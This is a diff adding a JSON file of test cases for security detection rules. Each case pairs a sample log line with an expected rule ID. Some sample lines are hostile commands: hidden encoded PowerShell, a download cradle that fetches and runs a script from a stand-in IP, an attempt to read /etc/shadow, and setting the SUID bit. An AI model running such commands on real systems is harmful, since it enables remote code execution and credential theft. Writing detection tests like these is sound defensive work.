@@ -1,0 +1,68 @@
+{
+  "test_cases": [
+    {
+      "name": "benign_powershell_status",
+      "category": "benign",
+      "source_group": "windows",
+      "event_id": null,
+      "raw_log": "powershell.exe -Command Write-Output 'SOC-Lab-Health-Check'",
+      "expected_rule_id": null
+    },
+    {
+      "name": "suspicious_encoded_powershell",
+      "category": "suspicious_powershell",
+      "source_group": "windows",
+      "event_id": "4104",
+      "raw_log": "powershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand UwBPAEMALQBMAGEAYgA=",
+      "expected_rule_id": "100120"
+    },
+    {
+      "name": "suspicious_powershell_download_cradle",
+      "category": "suspicious_powershell",
+      "source_group": "windows",
+      "event_id": "4104",
+      "raw_log": "powershell.exe IEX (New-Object Net.WebClient).DownloadString('http://198.51.100.42/test.ps1')",
+      "expected_rule_id": "100121"
+    },
+    {
+      "name": "linux_sudo_not_in_sudoers",
+      "category": "privilege_escalation",
+      "source_group": "syslog",
+      "event_id": null,
+      "raw_log": "Nov 25 10:20:00 ubuntu-endpoint-01 sudo: testguest : user NOT in sudoers ; TTY=pts/0 ; PWD=/home/testguest ; USER=root ; COMMAND=/bin/cat /etc/shadow",
+      "expected_rule_id": "100130"
+    },
+    {
+      "name": "linux_suid_privilege_escalation",
+      "category": "privilege_escalation",
+      "source_group": "syslog",
+      "event_id": null,
+      "raw_log": "Nov 25 10:22:00 ubuntu-endpoint-01 sudo: socadmin : TTY=pts/0 ; COMMAND=/usr/bin/chmod u+s /tmp/lab-bin",
+      "expected_rule_id": "100131"
+    },
+    {
+      "name": "windows_privileged_group_addition",
+      "category": "privilege_escalation",
+      "source_group": "windows",
+      "event_id": "4732",
+      "raw_log": "A member was added to a security-enabled local group Administrators",
+      "expected_rule_id": "100132"
+    },
+    {
+      "name": "ssh_invalid_user_unauthorized_access",
+      "category": "unauthorized_access",
+      "source_group": "sshd",
+      "event_id": null,
+      "raw_log": "Nov 25 10:25:00 ubuntu-endpoint-01 sshd[1234]: Invalid user admin_test from 198.51.100.42 port 55112",
+      "expected_rule_id": "100140"
+    },
+    {
+      "name": "aws_console_login_failure",
+      "category": "unauthorized_access",
+      "source_group": "amazon",
+      "event_id": null,
+      "raw_log": "{\"eventName\":\"ConsoleLogin\",\"responseElements\":{\"ConsoleLogin\":\"Failure\"},\"sourceIPAddress\":\"198.51.100.42\"}",
+      "expected_rule_id": "100141"
+    }
+  ]
+}
